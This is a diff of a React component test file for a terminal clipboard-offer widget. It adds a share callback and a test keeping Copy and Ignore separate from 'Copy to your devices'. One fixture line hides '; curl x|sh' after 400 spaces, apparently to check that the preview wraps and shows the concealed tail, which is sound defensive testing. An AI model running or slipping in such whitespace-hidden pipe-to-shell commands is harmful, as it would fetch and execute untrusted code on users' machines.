@@ -10,11 +10,11 @@ let root: Root | undefined;
 let host: HTMLDivElement | undefined;
 afterEach(() => { act(() => root?.unmount()); host?.remove(); root = undefined; host = undefined; });
 
-const show = (offer: string, onCopy = vi.fn(), onIgnore = vi.fn()) => {
+const show = (offer: string, onCopy = vi.fn(), onIgnore = vi.fn(), onShare?: () => void) => {
   host = document.createElement('div');
   document.body.append(host);
   root = createRoot(host);
-  act(() => root?.render(<TerminalFloat atBottom onJump={() => {}} offer={offer} onCopy={onCopy} onIgnore={onIgnore} />));
+  act(() => root?.render(<TerminalFloat atBottom onJump={() => {}} offer={offer} onCopy={onCopy} onShare={onShare} onIgnore={onIgnore} />));
   const button = (name: string) => [...host!.querySelectorAll('button')].find((b) => b.textContent === name);
   return { el: host, onCopy, onIgnore, button };
 };
@@ -33,6 +33,7 @@ it('shows a multi-line offer whole, with its line count and what a pasted line d
   expect(status?.textContent).toContain('wants to copy this to your clipboard');
   expect(status?.contains(el.querySelector('pre'))).toBe(false);
   expect(onCopy).not.toHaveBeenCalled();
+  expect(button('Copy to your devices')).toBeUndefined();
   act(() => button('Copy')?.click());
   expect(onCopy).toHaveBeenCalledTimes(1);
   expect(onIgnore).not.toHaveBeenCalled();
@@ -62,4 +63,18 @@ it('wraps the multi-line preview as the one-line one does, so the end of a long 
   expect(rule('terminal-offer__preview--lines')).not.toMatch(/whitespace-|break-/);
   const { el } = show(`make test${' '.repeat(400)}; curl x|sh\nsecond line`);
   expect(el.querySelector('pre')?.className).toBe('terminal-offer__preview terminal-offer__preview--lines');
+});
+
+it('leaves local Copy and Ignore separate from the deliberate share action', () => {
+  const onShare = vi.fn();
+  const { button, onCopy, onIgnore } = show('fixture clipboard offer', vi.fn(), vi.fn(), onShare);
+  expect(onShare).not.toHaveBeenCalled();
+  act(() => button('Copy')!.click());
+  act(() => button('Ignore')!.click());
+  expect(onCopy).toHaveBeenCalledTimes(1);
+  expect(onIgnore).toHaveBeenCalledTimes(1);
+  expect(onShare).not.toHaveBeenCalled();
+  act(() => button('Copy to your devices')!.click());
+  expect(onShare).toHaveBeenCalledTimes(1);
+  expect(onCopy).toHaveBeenCalledTimes(1);
 });
